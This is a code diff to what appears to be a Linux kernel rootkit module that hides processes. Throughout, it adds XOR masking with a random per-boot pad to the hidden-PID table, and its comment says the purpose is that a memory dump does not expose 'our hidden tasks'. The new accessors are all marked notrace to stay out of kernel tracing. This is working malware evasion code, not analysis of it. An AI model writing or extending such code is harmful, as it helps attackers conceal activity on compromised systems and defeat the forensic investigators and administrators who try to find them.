@@ -12,10 +12,39 @@ u64 child_start_times[MAX_CHILD_PIDS];
 int hidden_count = 0;
 int child_count = 0;
 static DEFINE_SPINLOCK(hidden_pids_lock);
-
+/* A memory dump must not hand over a plaintext pid list that points at our
+ * hidden tasks. Store the tables XOR-masked with a per-boot random pad; every
+ * writer/reader goes through these accessors. */
+static u32 nch_pid_pad;
+notrace void nch_pid_mask_init(void)
+{
+    u32 m = 0;
+    get_random_bytes(&m, sizeof(m));
+    if (!m)
+        m = 0x9e3779b9u;
+    WRITE_ONCE(nch_pid_pad, m);
+}
+static notrace int nch_enc_pid(int pid)
+{
+    return pid ^ (int)READ_ONCE(nch_pid_pad);
+}
+static notrace void nch_set_pid(int idx, int pid)
+{
+    WRITE_ONCE(hidden_pids[idx], nch_enc_pid(pid));
+}
+static notrace int nch_get_pid(int idx)
+{
+    return nch_enc_pid(READ_ONCE(hidden_pids[idx]));
+}
 static notrace u64 pid_start_time(const struct task_struct *t);
 static notrace void child_prune_locked(void);
 
+notrace int nch_hidden_pid_at(int idx)
+{
+    if (idx < 0 || idx >= MAX_HIDDEN_PIDS)
+        return -1;
+    return nch_get_pid(idx);
+}
 notrace int hidden_pid_count(void)
 {
     unsigned long flags;
@@ -52,12 +81,12 @@ notrace int hidden_live_count(void)
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
         bool in_child = false;
-        if (hidden_pids[i] <= 0 ||
-            !pid_task(find_vpid(hidden_pids[i]), PIDTYPE_PID))
+        int hp = nch_get_pid(i);
+        if (hp <= 0 || !pid_task(find_vpid(hp), PIDTYPE_PID))
             continue;
         /* task_newtask records the child in both tables; count it once. */
         for (j = 0; j < child_count; j++) {
-            if (child_pids[j] == hidden_pids[i]) {
+            if (child_pids[j] == hp) {
                 in_child = true;
                 break;
             }
@@ -89,8 +118,8 @@ notrace int hidden_pids_snapshot(int *dst, int max_entries)
         n = MAX_HIDDEN_PIDS;
     if (n > max_entries)
         n = max_entries;
-    if (n > 0)
-        memcpy(dst, hidden_pids, n * sizeof(int));
+    for (int i = 0; i < n; i++)
+        dst[i] = nch_get_pid(i);
     spin_unlock_irqrestore(&hidden_pids_lock, flags);
 
     return n;
@@ -246,9 +275,8 @@ static notrace void hidden_prune_locked(void)
     for (i = 0; i < hidden_count; i++) {
         struct task_struct *t;
         bool keep;
-
         rcu_read_lock();
-        t = pid_task(find_vpid(hidden_pids[i]), PIDTYPE_PID);
+        t = pid_task(find_vpid(nch_get_pid(i)), PIDTYPE_PID);
         if (t) {
             struct task_struct *l = rcu_dereference(t->group_leader);
             if (l)
@@ -258,7 +286,7 @@ static notrace void hidden_prune_locked(void)
                pid_start_time(t) == hidden_start_times[i];
         rcu_read_unlock();
         if (keep) {
-            hidden_pids[w] = hidden_pids[i];
+            nch_set_pid(w, nch_get_pid(i));
             hidden_start_times[w] = hidden_start_times[i];
             w++;
         }
@@ -304,17 +332,17 @@ notrace void add_hidden_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-         if (hidden_pids[i] == pid) {
+         if (nch_get_pid(i) == pid) {
              if (start_time_ns)
                  hidden_start_times[i] = start_time_ns;
              goto out;
          }
     }
-
     if (hidden_count >= MAX_HIDDEN_PIDS)
         hidden_prune_locked();
     if (hidden_count < MAX_HIDDEN_PIDS) {
-        hidden_pids[hidden_count++] = pid;
+        nch_set_pid(hidden_count, pid);
+        hidden_count++;
         hidden_start_times[hidden_count - 1] = start_time_ns;
     }
 out:
@@ -337,7 +365,7 @@ notrace int is_hidden_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-         if (hidden_pids[i] == pid) {
+         if (nch_get_pid(i) == pid) {
              found = 1;
              st = hidden_start_times[i];
              break;
